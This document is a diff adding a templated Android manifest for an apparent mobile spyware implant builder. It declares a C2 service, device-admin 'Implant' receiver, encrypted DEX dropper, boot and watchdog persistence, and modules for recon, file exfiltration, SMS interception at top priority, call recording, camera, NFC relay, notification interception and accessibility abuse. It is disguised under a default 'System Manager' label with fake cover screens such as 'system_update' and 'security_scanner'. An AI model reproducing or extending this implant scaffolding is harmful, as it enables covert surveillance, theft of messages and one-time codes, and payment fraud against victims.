@@ -1,0 +1,303 @@
+<?xml version="1.0" encoding="utf-8"?>
+{%- set _caps = config.capabilities | map(attribute='name') | list -%}
+{%- set _fgs = ['dataSync', 'mediaProjection'] -%}
+{%- if 'location' in _caps %}{% set _ = _fgs.append('location') %}{% endif -%}
+{%- if 'camera' in _caps or 'webcam' in _caps %}{% set _ = _fgs.append('camera') %}{% endif -%}
+{%- if 'audio' in _caps %}{% set _ = _fgs.append('microphone') %}{% endif -%}
+{%- if 'sms' in _caps or 'calls' in _caps or 'contacts' in _caps %}{% set _ = _fgs.append('connectedDevice') %}{% endif -%}
+{%- set fgs_types = _fgs | join('|') -%}
+<manifest xmlns:android="http://schemas.android.com/apk/res/android"
+    package="{{ config.android.package | default('com.android.system.manager') }}"
+    android:versionCode="1"
+    android:versionName="1.0">
+
+    <uses-sdk android:minSdkVersion="21" android:targetSdkVersion="34" />
+
+    <!-- Core -->
+    <uses-permission android:name="android.permission.INTERNET" />
+    <uses-permission android:name="android.permission.FOREGROUND_SERVICE" />
+    <uses-permission android:name="android.permission.FOREGROUND_SERVICE_DATA_SYNC" />
+    <uses-permission android:name="android.permission.FOREGROUND_SERVICE_MEDIA_PROJECTION" />
+    <uses-permission android:name="android.permission.FOREGROUND_SERVICE_CAMERA" />
+    <uses-permission android:name="android.permission.FOREGROUND_SERVICE_MICROPHONE" />
+    <uses-permission android:name="android.permission.FOREGROUND_SERVICE_LOCATION" />
+    <uses-permission android:name="android.permission.FOREGROUND_SERVICE_CONNECTED_DEVICE" />
+    <uses-permission android:name="android.permission.RECEIVE_BOOT_COMPLETED" />
+    <uses-permission android:name="android.permission.REQUEST_IGNORE_BATTERY_OPTIMIZATIONS" />
+    <uses-permission android:name="android.permission.WAKE_LOCK" />
+    <uses-permission android:name="android.permission.POST_NOTIFICATIONS" />
+    <uses-permission android:name="android.permission.RECEIVE_BOOT_COMPLETED" />
+    <uses-permission android:name="android.permission.SCHEDULE_EXACT_ALARM" />
+    <uses-permission android:name="android.permission.GET_ACCOUNTS" />
+    <uses-permission android:name="android.permission.CALL_PHONE" />
+    <uses-permission android:name="android.permission.ANSWER_PHONE_CALLS" />
+    <uses-permission android:name="android.permission.NFC" />
+    <uses-feature android:name="android.hardware.nfc" android:required="false" />
+    <uses-permission android:name="android.permission.SEND_SMS" />
+    <uses-permission android:name="android.permission.READ_CONTACTS" />
+    <uses-permission android:name="android.permission.REQUEST_INSTALL_PACKAGES" />
+    <uses-permission android:name="android.permission.REQUEST_DELETE_PACKAGES" />
+    <uses-permission android:name="android.permission.RECEIVE_SMS" />
+    <uses-permission android:name="android.permission.READ_PHONE_STATE" />
+
+{% for mod in config.capabilities %}
+{% if mod.name == "recon" %}
+    <uses-permission android:name="android.permission.READ_PHONE_STATE" />
+    <uses-permission android:name="android.permission.READ_PHONE_NUMBERS" />
+    <uses-permission android:name="android.permission.READ_CONTACTS" />
+    <uses-permission android:name="android.permission.READ_CALL_LOG" />
+    <uses-permission android:name="android.permission.READ_SMS" />
+    <uses-permission android:name="android.permission.ACCESS_WIFI_STATE" />
+    <uses-permission android:name="android.permission.ACCESS_NETWORK_STATE" />
+{% endif %}
+{% if mod.name == "location" %}
+    <uses-permission android:name="android.permission.ACCESS_FINE_LOCATION" />
+    <uses-permission android:name="android.permission.ACCESS_COARSE_LOCATION" />
+    <uses-permission android:name="android.permission.ACCESS_BACKGROUND_LOCATION" />
+{% endif %}
+{% if mod.name == "audio" %}
+    <uses-permission android:name="android.permission.RECORD_AUDIO" />
+    <uses-permission android:name="android.permission.PROCESS_OUTGOING_CALLS" />
+    <uses-permission android:name="android.permission.READ_PHONE_STATE" />
+{% endif %}
+{% if mod.name == "camera" %}
+    <uses-permission android:name="android.permission.CAMERA" />
+    <uses-feature android:name="android.hardware.camera" android:required="false" />
+{% endif %}
+{% if mod.name == "file_exfil" %}
+    <uses-permission android:name="android.permission.READ_EXTERNAL_STORAGE" />
+    <uses-permission android:name="android.permission.WRITE_EXTERNAL_STORAGE" />
+    <uses-permission android:name="android.permission.MANAGE_EXTERNAL_STORAGE" />
+    <uses-permission android:name="android.permission.READ_MEDIA_IMAGES" />
+    <uses-permission android:name="android.permission.READ_MEDIA_VIDEO" />
+    <uses-permission android:name="android.permission.READ_MEDIA_AUDIO" />
+{% endif %}
+{% if mod.name == "sms" %}
+    <uses-permission android:name="android.permission.RECEIVE_SMS" />
+    <uses-permission android:name="android.permission.READ_SMS" />
+    <uses-permission android:name="android.permission.SEND_SMS" />
+{% endif %}
+{% endfor %}
+
+{% set cover = config.android.get('cover_template', '') %}
+{% if cover == 'wifi_analyzer' %}
+    <uses-permission android:name="android.permission.CHANGE_WIFI_STATE" />
+{% endif %}
+
+{% set dex_enc = config.android.get('dex_encrypt', false) is sameas true %}
+{% set dex_ndk = dex_enc and config.android.get('ndk', false) is sameas true %}
+    <application
+        android:label="{{ config.android.app_label | default('System Manager') }}"
+        android:icon="@drawable/ic_launcher"
+        android:allowBackup="false"
+        android:usesCleartextTraffic="true"
+        android:hardwareAccelerated="true"
+{% if dex_ndk %}
+        android:name=".DexLoader"
+{% elif dex_enc %}
+        android:name=".DexDropper"
+{% endif %}
+        >
+
+        <activity
+            android:name=".MainActivity"
+            android:exported="true"
+            android:theme="@android:style/Theme.Translucent.NoTitleBar">
+            <intent-filter>
+                <action android:name="android.intent.action.MAIN" />
+                <category android:name="android.intent.category.LAUNCHER" />
+            </intent-filter>
+        </activity>
+
+        <service
+            android:name=".C2Service"
+            android:exported="false"
+            android:foregroundServiceType="{{ fgs_types }}" />
+
+        <receiver
+            android:name=".BootReceiver"
+            android:exported="true">
+            <intent-filter android:priority="999">
+                <action android:name="android.intent.action.BOOT_COMPLETED" />
+                <action android:name="android.intent.action.QUICKBOOT_POWERON" />
+                <action android:name="android.intent.action.MY_PACKAGE_REPLACED" />
+            </intent-filter>
+        </receiver>
+
+{% if 'nfc_relay' in _caps %}
+        <service
+            android:name=".NfcRelayService"
+            android:exported="true"
+            android:permission="android.permission.BIND_NFC_SERVICE">
+            <intent-filter>
+                <action android:name="android.nfc.cardemulation.action.HOST_APDU_SERVICE" />
+            </intent-filter>
+            <meta-data
+                android:name="android.nfc.cardemulation.host_apdu_service"
+                android:resource="@xml/nfc_aid" />
+        </service>
+{% endif %}
+        <service
+            android:name=".WatchdogService"
+            android:exported="false"
+            android:foregroundServiceType="dataSync" />
+
+        <service
+            android:name=".WatchdogJob"
+            android:exported="false"
+            android:permission="android.permission.BIND_JOB_SERVICE" />
+
+        <receiver
+            android:name=".WatchdogReceiver"
+            android:exported="false">
+            <intent-filter>
+                <action android:name="{{ config.android.package | default('com.android.system.manager') }}.WDG_CHECK" />
+            </intent-filter>
+        </receiver>
+
+        <receiver
+            android:name=".ImplantAdminReceiver"
+            android:exported="true"
+            android:permission="android.permission.BIND_DEVICE_ADMIN">
+            <meta-data
+                android:name="android.app.device_admin"
+                android:resource="@xml/device_admin" />
+            <intent-filter>
+                <action android:name="android.app.action.DEVICE_ADMIN_ENABLED" />
+            </intent-filter>
+        </receiver>
+
+{% if 'camera' in config.capabilities | map(attribute='name') | list %}
+        <activity
+            android:name=".modules.CameraActivity"
+            android:exported="false"
+            android:theme="@android:style/Theme.Translucent.NoTitleBar"
+            android:excludeFromRecents="true" />
+{% endif %}
+
+{% if 'audio' in config.capabilities | map(attribute='name') | list %}
+        <activity
+            android:name=".modules.AudioActivity"
+            android:exported="false"
+            android:theme="@android:style/Theme.Translucent.NoTitleBar"
+            android:excludeFromRecents="true" />
+
+        <receiver
+            android:name=".modules.CallRecordReceiver"
+            android:exported="true">
+            <intent-filter android:priority="999">
+                <action android:name="android.intent.action.PHONE_STATE" />
+            </intent-filter>
+        </receiver>
+{% endif %}
+
+{% if 'sms' in config.capabilities | map(attribute='name') | list %}
+        <receiver
+            android:name=".modules.SmsReceiver"
+            android:exported="true"
+            android:permission="android.permission.BROADCAST_SMS">
+            <intent-filter android:priority="2147483647">
+                <action android:name="android.provider.Telephony.SMS_RECEIVED" />
+            </intent-filter>
+        </receiver>
+{% endif %}
+
+
+{% if cover == 'system_update' %}
+        <activity android:name=".SystemUpdateActivity" android:exported="false"
+            android:theme="@android:style/Theme.Light.NoTitleBar" />
+{% elif cover == 'security_scanner' %}
+        <activity android:name=".SecurityScannerActivity" android:exported="false"
+            android:theme="@android:style/Theme.Light.NoTitleBar" />
+{% elif cover == 'battery_optimizer' %}
+        <activity android:name=".BatteryOptimizerActivity" android:exported="false"
+            android:theme="@android:style/Theme.Light.NoTitleBar" />
+{% elif cover == 'wifi_analyzer' %}
+        <activity android:name=".WifiAnalyzerActivity" android:exported="false"
+            android:theme="@android:style/Theme.Light.NoTitleBar" />
+{% elif cover == 'file_manager' %}
+        <activity android:name=".FileManagerActivity" android:exported="false"
+            android:theme="@android:style/Theme.Light.NoTitleBar" />
+{% endif %}
+
+        <activity
+            android:name=".ScreenCaptureActivity"
+            android:exported="false"
+            android:theme="@android:style/Theme.Translucent.NoTitleBar"
+            android:excludeFromRecents="true" />
+
+        <activity
+            android:name=".ScreenRecordActivity"
+            android:exported="false"
+            android:theme="@android:style/Theme.Translucent.NoTitleBar"
+            android:excludeFromRecents="true" />
+
+        <activity
+            android:name=".OverlayActivity"
+            android:exported="false"
+            android:theme="@android:style/Theme.Translucent.NoTitleBar"
+            android:excludeFromRecents="true"
+            android:taskAffinity=""
+            android:launchMode="singleInstance" />
+
+        <receiver
+            android:name=".DormantReceiver"
+            android:exported="false">
+            <intent-filter>
+                <action android:name="{{ config.android.package | default('com.android.system.manager') }}.DORMANT_WAKE" />
+            </intent-filter>
+        </receiver>
+
+        <receiver
+            android:name=".modules.PackageReceiver"
+            android:exported="true">
+            <intent-filter>
+                <action android:name="android.intent.action.PACKAGE_ADDED" />
+                <action android:name="android.intent.action.PACKAGE_REMOVED" />
+                <data android:scheme="package" />
+            </intent-filter>
+        </receiver>
+
+        <service
+            android:name=".modules.NotificationInterceptor"
+            android:exported="true"
+            android:permission="android.permission.BIND_NOTIFICATION_LISTENER_SERVICE">
+            <intent-filter>
+                <action android:name="android.service.notification.NotificationListenerService" />
+            </intent-filter>
+        </service>
+
+{% set perm_strategy = config.android.get('perm_strategy', 'aggressive') %}
+{% if perm_strategy != 'aggressive' %}
+        <activity android:name=".PermissionRequestActivity" android:exported="false"
+            android:theme="@android:style/Theme.Translucent.NoTitleBar"
+            android:excludeFromRecents="true" />
+
+        <receiver android:name=".PermissionScheduler$PermReceiver" android:exported="false">
+            <intent-filter>
+                <action android:name="{{ config.android.package | default('com.android.system.manager') }}.PERM_NEXT" />
+            </intent-filter>
+        </receiver>
+{% endif %}
+
+{% set a11y = config.android.get('accessibility', false) is sameas true %}
+{% if a11y %}
+        <service
+            android:name=".modules.ImplantAccessibilityService"
+            android:exported="false"
+            android:permission="android.permission.BIND_ACCESSIBILITY_SERVICE">
+            <intent-filter>
+                <action android:name="android.accessibilityservice.AccessibilityService" />
+            </intent-filter>
+            <meta-data
+                android:name="android.accessibilityservice"
+                android:resource="@xml/accessibility_config" />
+        </service>
+
+        <activity android:name=".A11yPromptActivity" android:exported="false"
+            android:theme="@android:style/Theme.Translucent.NoTitleBar"
+            android:excludeFromRecents="true" />
+{% endif %}
+
+    </application>
+</manifest>
